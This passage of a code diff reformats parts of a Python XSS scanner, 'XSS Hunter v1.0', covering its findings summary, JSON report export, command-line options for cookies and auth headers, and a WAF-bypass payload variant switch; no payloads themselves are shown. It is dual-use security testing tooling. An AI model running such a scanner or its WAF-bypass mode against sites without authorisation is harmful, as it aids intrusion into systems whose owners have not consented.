     cprint(f"\n[*] Crawl complete. Pages visited: {page_count}", Color.CYAN)
     return all_findings
 
+
 # ─────────────────────────────────────────────
 #  REPORTING
 # ─────────────────────────────────────────────
 
+
 def print_summary(findings, elapsed):
-    xss_high   = [f for f in findings if f.get("severity") == "HIGH"   and "XSS" in f["type"]]
-    xss_medium = [f for f in findings if f.get("severity") == "MEDIUM" and "XSS" in f["type"]]
-    dom_sinks  = [f for f in findings if f["type"] == "DOM_SINK"]
-    waf_info   = [f for f in findings if f["type"] == "WAF_DETECTED"]
-    other_info = [f for f in findings if f.get("severity") == "INFO"   and "XSS" not in f["type"] and f["type"] != "WAF_DETECTED"]
+    xss_high = [
+        f for f in findings if f.get("severity") == "HIGH" and "XSS" in f["type"]
+    ]
+    xss_medium = [
+        f for f in findings if f.get("severity") == "MEDIUM" and "XSS" in f["type"]
+    ]
+    dom_sinks = [f for f in findings if f["type"] == "DOM_SINK"]
+    waf_info = [f for f in findings if f["type"] == "WAF_DETECTED"]
+    other_info = [
+        f
+        for f in findings
+        if f.get("severity") == "INFO"
+        and "XSS" not in f["type"]
+        and f["type"] != "WAF_DETECTED"
+    ]
 
     cprint("\n" + "═" * 60, Color.CYAN)
     cprint("  SCAN SUMMARY", Color.CYAN, bold=True)
     cprint("═" * 60, Color.CYAN)
     cprint(f"  Time elapsed   : {elapsed:.1f}s", Color.WHITE)
     cprint(f"  Total findings : {len(findings)}", Color.WHITE)
-    cprint(f"  HIGH (XSS)     : {len(xss_high)}", Color.RED if xss_high else Color.GREEN, bold=bool(xss_high))
-    cprint(f"  MEDIUM (XSS)   : {len(xss_medium)}", Color.YELLOW if xss_medium else Color.GREEN)
-    cprint(f"  DOM Sinks      : {len(dom_sinks)}", Color.MAGENTA if dom_sinks else Color.GREEN)
-    cprint(f"  WAF Detected   : {len(waf_info)}", Color.YELLOW if waf_info else Color.GREEN)
+    cprint(
+        f"  HIGH (XSS)     : {len(xss_high)}",
+        Color.RED if xss_high else Color.GREEN,
+        bold=bool(xss_high),
+    )
+    cprint(
+        f"  MEDIUM (XSS)   : {len(xss_medium)}",
+        Color.YELLOW if xss_medium else Color.GREEN,
+    )
+    cprint(
+        f"  DOM Sinks      : {len(dom_sinks)}",
+        Color.MAGENTA if dom_sinks else Color.GREEN,
+    )
+    cprint(
+        f"  WAF Detected   : {len(waf_info)}", Color.YELLOW if waf_info else Color.GREEN
+    )
     cprint("═" * 60 + "\n", Color.CYAN)
 
     if xss_high:
         cprint("  HIGH Severity XSS Findings:", Color.RED, bold=True)
         for i, f in enumerate(xss_high, 1):
-            cprint(f"  {i}. {f.get('url','')[:100]}", Color.RED)
-            cprint(f"     Payload : {f.get('payload','')[:80]}", Color.GREY)
-            cprint(f"     Detail  : {f.get('detail','')}", Color.GREY)
+            cprint(f"  {i}. {f.get('url', '')[:100]}", Color.RED)
+            cprint(f"     Payload : {f.get('payload', '')[:80]}", Color.GREY)
+            cprint(f"     Detail  : {f.get('detail', '')}", Color.GREY)
 
     if dom_sinks:
         cprint("\n  DOM Sink Warnings:", Color.MAGENTA, bold=True)
@@ -794,29 +1064,32 @@ def print_summary(findings, elapsed):
         for f in dom_sinks:
             key = f.get("sink", "")
             if key not in shown:
-                cprint(f"  • {f.get('detail','')}", Color.MAGENTA)
+                cprint(f"  • {f.get('detail', '')}", Color.MAGENTA)
                 shown.add(key)
 
     if waf_info:
         cprint("\n  WAF Info:", Color.YELLOW, bold=True)
         for f in waf_info:
-            cprint(f"  • {f.get('detail','')}", Color.YELLOW)
+            cprint(f"  • {f.get('detail', '')}", Color.YELLOW)
+
 
 def export_json(findings, path):
     report = {
-        "tool":      "XSS Hunter v1.0",
-        "author":    "G4MEOVER18 (Yanis)",
+        "tool": "XSS Hunter v1.0",
+        "author": "G4MEOVER18 (Yanis)",
         "timestamp": datetime.utcnow().isoformat() + "Z",
-        "total":     len(findings),
-        "findings":  findings,
+        "total": len(findings),
+        "findings": findings,
     }
     with open(path, "w", encoding="utf-8") as fh:
         json.dump(report, fh, indent=2, ensure_ascii=False)
     cprint(f"\n[+] JSON report saved: {path}", Color.GREEN)
 
+
 # ─────────────────────────────────────────────
 #  CLI ARGUMENT PARSING
 # ─────────────────────────────────────────────
+
 
 def parse_args():
     parser = argparse.ArgumentParser(
@@ -833,18 +1106,32 @@ Examples:
   python xss_hunter.py -u "https://target.com/page" --headers "Authorization: Bearer token"
 
 Inspired by XSStrike (s0md3v): https://github.com/s0md3v/XSStrike
-        """
+        """,
     )
-    parser.add_argument("-u", "--url",        required=True, help="Target URL")
-    parser.add_argument("--crawl",            action="store_true", help="Crawl same-domain links")
-    parser.add_argument("--max-pages",        type=int, default=50, help="Max pages to crawl (default: 50)")
-    parser.add_argument("--cookies",          help='Cookies string, e.g. "session=abc; role=user"')
-    parser.add_argument("--headers",          help='Extra headers, e.g. "X-Custom: value\\nAuthorization: Bearer t"')
-    parser.add_argument("--json",             metavar="FILE", help="Export findings to JSON file")
-    parser.add_argument("--variants",         action="store_true", help="Generate WAF-bypass payload variants")
-    parser.add_argument("-v", "--verbose",    action="count", default=0, help="Verbosity (-v or -vv)")
-    parser.add_argument("--no-banner",        action="store_true", help="Suppress ASCII banner")
+    parser.add_argument("-u", "--url", required=True, help="Target URL")
+    parser.add_argument("--crawl", action="store_true", help="Crawl same-domain links")
+    parser.add_argument(
+        "--max-pages", type=int, default=50, help="Max pages to crawl (default: 50)"
+    )
+    parser.add_argument(
+        "--cookies", help='Cookies string, e.g. "session=abc; role=user"'
+    )
+    parser.add_argument(
+        "--headers",
+        help='Extra headers, e.g. "X-Custom: value\\nAuthorization: Bearer t"',
+    )
+    parser.add_argument("--json", metavar="FILE", help="Export findings to JSON file")
+    parser.add_argument(
+        "--variants", action="store_true", help="Generate WAF-bypass payload variants"
+    )
+    parser.add_argument(
+        "-v", "--verbose", action="count", default=0, help="Verbosity (-v or -vv)"
+    )
+    parser.add_argument(
+        "--no-banner", action="store_true", help="Suppress ASCII banner"
+    )
     return parser.parse_args()
+
 
 def parse_cookies(cookie_str):
     """Parse 'name=val; name2=val2' into dict."""
@@ -858,6 +1145,7 @@ def parse_cookies(cookie_str):
             result[k.strip()] = v.strip()
     return result
 
+
 def parse_headers(header_str):
     """Parse 'Name: value\\nName2: value2' into dict."""
     if not header_str:
@@ -869,9 +1157,11 @@ def parse_headers(header_str):
             result[k.strip()] = v.strip()
     return result
 
+
 # ─────────────────────────────────────────────
 #  MAIN ENTRY POINT
 # ─────────────────────────────────────────────
+
 
 def main():
     args = parse_args()
@@ -885,16 +1175,19 @@ def main():
         cprint("[!] URL must start with http:// or https://", Color.RED)
         sys.exit(1)
 
-    cookies     = parse_cookies(args.cookies)
-    headers     = parse_headers(args.headers) if args.headers else {}
-    verbosity   = args.verbose
+    cookies = parse_cookies(args.cookies)
+    headers = parse_headers(args.headers) if args.headers else {}
+    verbosity = args.verbose
     use_variants = args.variants
 
     cprint(f"[*] Target      : {args.url}", Color.WHITE)
     cprint(f"[*] Crawl mode  : {'ON' if args.crawl else 'OFF'}", Color.WHITE)
     cprint(f"[*] WAF Bypass  : {'ON' if use_variants else 'OFF'}", Color.WHITE)
     cprint(f"[*] Payloads    : {len(PAYLOADS)}", Color.WHITE)
-    cprint(f"[*] Verbosity   : {'HIGH' if verbosity >= 2 else 'MEDIUM' if verbosity == 1 else 'LOW'}", Color.WHITE)
+    cprint(
+        f"[*] Verbosity   : {'HIGH' if verbosity >= 2 else 'MEDIUM' if verbosity == 1 else 'LOW'}",
+        Color.WHITE,
+    )
     if cookies:
         cprint(f"[*] Cookies     : {len(cookies)} key(s)", Color.WHITE)
     cprint("")
